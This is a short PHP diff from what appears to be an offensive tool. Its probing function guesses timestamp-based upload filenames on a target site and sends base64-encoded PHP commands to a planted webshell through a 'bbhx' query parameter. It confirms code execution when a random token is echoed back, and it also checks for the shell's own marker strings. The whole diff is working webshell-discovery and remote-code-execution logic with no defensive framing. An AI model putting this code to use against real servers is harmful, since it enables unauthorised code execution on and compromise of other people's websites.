@@ -169,7 +169,9 @@ function pe_hex_us($hex) {
 function pe_probe_seq(Http $h, $base, $ext, $conc, $limit, $deadline, callable $next) {
     $mh = curl_multi_init();
     $active = []; $probed = 0; $done = 0; $codes = []; $hit = null; $exec = false;
-    $query = '?bbhx=' . rawurlencode('echo BBHX_OK');
+    // aksi php + token acak yang GAK ada di URL (anti false-positive 404 page yang mantulin query)
+    $tok = 'BBHX_OK_' . bin2hex(random_bytes(5));
+    $query = '?bbhx=php&c=' . rawurlencode(base64_encode('echo ' . var_export($tok, true) . ';'));
     $mk = function ($us) use ($h, $base, $ext, $query) {
         $ch = curl_init(rtrim($base, '/') . '/' . pe_us_hex($us) . '.' . $ext . $query);
         curl_setopt_array($ch, [
@@ -208,7 +210,7 @@ function pe_probe_seq(Http $h, $base, $ext, $conc, $limit, $deadline, callable $
                 $body = (string) curl_multi_getcontent($ch);
                 $codes[$code] = ($codes[$code] ?? 0) + 1;
                 if ($code === 200 && $hit === null) {
-                    if (has($body, 'BBHX_OK')) {
+                    if (has($body, $tok)) {
                         $hit = preg_replace('/\?.*$/', '', (string) curl_getinfo($ch, CURLINFO_EFFECTIVE_URL));
                         $exec = true;
                     } elseif (has($body, 'bbhx webshell') || has($body, 'semua exec function disabled')) {
